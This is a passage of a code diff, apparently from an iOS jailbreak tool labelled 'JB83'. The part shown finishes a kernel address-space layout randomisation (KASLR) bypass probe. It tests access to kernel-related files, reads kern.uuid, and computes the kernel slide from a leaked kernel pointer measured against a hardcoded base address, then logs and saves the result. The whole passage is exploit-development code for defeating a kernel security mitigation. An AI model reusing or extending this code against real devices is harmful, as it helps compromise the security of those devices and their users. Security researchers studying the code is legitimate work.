+                             path, fd, fsize, magic, magicName, hexhdr]);
+                    } else {
+                        log([NSString stringWithFormat:@"JB83: PD OPEN_NOREAD %@ fd=%d read=%ld", path, fd, nread]);
+                    }
+                    if (sym_fclose) sym_fclose(fd);
+                } else {
+                    if (sr == 0) {
+                        log([NSString stringWithFormat:@"JB83: PD EXISTS_NOACCESS %@", path]);
+                    } else {
+                        log([NSString stringWithFormat:@"JB83: PD NOTFOUND %@", path]);
+                    }
+                }
+            }
+        }
+
+        if (sym_sysctl) {
+            char uuid[64] = {0};
+            size_t ulen = sizeof(uuid);
+            if (sym_sysctl("kern.uuid", uuid, &ulen, NULL, 0) == 0) {
+                log([NSString stringWithFormat:@"JB83: PD kern.uuid=%s (offline symbolication key)", uuid]);
+                results[@"kern_uuid"] = [NSString stringWithUTF8String:uuid];
+            }
+        }
+
+        log([NSString stringWithFormat:@"JB83: Phase D done: found=%d readable=%d", pD_found, pD_readable]);
+        results[@"pD_found"] = @(pD_found);
+        results[@"pD_readable"] = @(pD_readable);
+
+        // ── Verdict ──
+        NSString *verdict;
+        if (total_kptrs > 0) {
+            uint64_t slide = 0;
+            if (best_leaked) {
+                uint64_t unslid = 0xFFFFFE0007004000ULL;
+                slide = (best_leaked & ~0x3FFFULL) - unslid;
+            }
+            verdict = [NSString stringWithFormat:@"KASLR_%d_best_0x%llx_slide_0x%llx", total_kptrs, best_leaked, slide];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_KASLR_maps_%d_sysctl_%d_ports_%d_kc_%d",
+                       pA_maps, pB_leaks, pC_responded, pD_readable];
+        }
+
+        results[@"verdict"] = verdict;
+        results[@"total_kptrs"] = @(total_kptrs);
+        if (best_leaked) results[@"leaked"] = [NSString stringWithFormat:@"0x%llx", best_leaked];
+        log([NSString stringWithFormat:@"JB83: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB83-kaslr-checkpoint.json", results);
         done(results);
     });
 }
